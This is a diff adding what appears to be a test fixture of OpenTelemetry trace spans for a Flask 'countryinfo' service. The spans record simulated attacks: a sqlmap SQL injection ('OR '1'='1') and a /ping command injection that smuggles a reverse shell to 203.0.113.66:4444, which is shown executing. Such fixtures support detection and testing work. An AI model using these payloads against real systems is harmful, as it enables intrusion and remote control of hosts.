@@ -1,0 +1,220 @@
+{
+ "resourceSpans": [
+  {
+   "resource": {
+    "attributes": [
+     {
+      "key": "service.name",
+      "value": {
+       "stringValue": "countryinfo"
+      }
+     },
+     {
+      "key": "service.version",
+      "value": {
+       "stringValue": "1.0.0"
+      }
+     },
+     {
+      "key": "k8s.namespace.name",
+      "value": {
+       "stringValue": "test-files"
+      }
+     },
+     {
+      "key": "k8s.pod.name",
+      "value": {
+       "stringValue": "countryinfo-7d9f8b6c5d-x2k4p"
+      }
+     },
+     {
+      "key": "k8s.node.name",
+      "value": {
+       "stringValue": "worker-1"
+      }
+     },
+     {
+      "key": "host.name",
+      "value": {
+       "stringValue": "countryinfo-7d9f8b6c5d-x2k4p"
+      }
+     }
+    ]
+   },
+   "scopeSpans": [
+    {
+     "scope": {
+      "name": "opentelemetry.instrumentation.flask",
+      "version": "0.59b0"
+     },
+     "spans": [
+      {
+       "traceId": "41a91cc25ec5659c4b7457b2cee7537f",
+       "spanId": "8312b9d366245765",
+       "name": "GET /user",
+       "kind": 2,
+       "startTimeUnixNano": "1797495014000000000",
+       "endTimeUnixNano": "1797495014018000000",
+       "attributes": [
+        {
+         "key": "http.request.method",
+         "value": {
+          "stringValue": "GET"
+         }
+        },
+        {
+         "key": "url.path",
+         "value": {
+          "stringValue": "/user"
+         }
+        },
+        {
+         "key": "url.query",
+         "value": {
+          "stringValue": "name=' OR '1'='1"
+         }
+        },
+        {
+         "key": "client.address",
+         "value": {
+          "stringValue": "203.0.113.66"
+         }
+        },
+        {
+         "key": "user_agent.original",
+         "value": {
+          "stringValue": "sqlmap/1.9#stable (https://sqlmap.org)"
+         }
+        },
+        {
+         "key": "http.response.status_code",
+         "value": {
+          "intValue": "500"
+         }
+        }
+       ],
+       "status": {
+        "code": 2,
+        "message": "HTTP 500"
+       }
+      },
+      {
+       "traceId": "41a91cc25ec5659c4b7457b2cee7537f",
+       "spanId": "5647e6fcc90d154d",
+       "name": "SELECT countryinfo",
+       "kind": 3,
+       "startTimeUnixNano": "1797495014002000128",
+       "endTimeUnixNano": "1797495014008000128",
+       "attributes": [
+        {
+         "key": "db.system.name",
+         "value": {
+          "stringValue": "sqlite"
+         }
+        },
+        {
+         "key": "db.query.text",
+         "value": {
+          "stringValue": "SELECT * FROM users WHERE name = '' OR '1'='1'"
+         }
+        },
+        {
+         "key": "error.type",
+         "value": {
+          "stringValue": "sqlite3.OperationalError"
+         }
+        }
+       ],
+       "status": {
+        "code": 2,
+        "message": "sqlite3.OperationalError"
+       },
+       "parentSpanId": "8312b9d366245765"
+      },
+      {
+       "traceId": "545a70019936cf88744185133577a965",
+       "spanId": "0328c63a0b154f9e",
+       "name": "GET /ping",
+       "kind": 2,
+       "startTimeUnixNano": "1797495125000000000",
+       "endTimeUnixNano": "1797495126200000000",
+       "attributes": [
+        {
+         "key": "http.request.method",
+         "value": {
+          "stringValue": "GET"
+         }
+        },
+        {
+         "key": "url.path",
+         "value": {
+          "stringValue": "/ping"
+         }
+        },
+        {
+         "key": "url.query",
+         "value": {
+          "stringValue": "host=127.0.0.1;sh -i >& /dev/tcp/203.0.113.66/4444 0>&1"
+         }
+        },
+        {
+         "key": "client.address",
+         "value": {
+          "stringValue": "203.0.113.66"
+         }
+        },
+        {
+         "key": "user_agent.original",
+         "value": {
+          "stringValue": "curl/8.11.0"
+         }
+        },
+        {
+         "key": "http.response.status_code",
+         "value": {
+          "intValue": "200"
+         }
+        }
+       ],
+       "status": {
+        "code": 1
+       }
+      },
+      {
+       "traceId": "545a70019936cf88744185133577a965",
+       "spanId": "356324ceff8bcd8f",
+       "name": "exec ping",
+       "kind": 1,
+       "startTimeUnixNano": "1797495125003000064",
+       "endTimeUnixNano": "1797495126193000064",
+       "attributes": [
+        {
+         "key": "process.executable.name",
+         "value": {
+          "stringValue": "sh"
+         }
+        },
+        {
+         "key": "process.command_line",
+         "value": {
+          "stringValue": "ping -c 1 127.0.0.1;sh -i >& /dev/tcp/203.0.113.66/4444 0>&1"
+         }
+        },
+        {
+         "key": "process.exit.code",
+         "value": {
+          "intValue": "0"
+         }
+        }
+       ],
+       "status": {
+        "code": 1
+       },
+       "parentSpanId": "0328c63a0b154f9e"
+      }
+     ]
+    }
+   ]
+  }
+ ]
+}
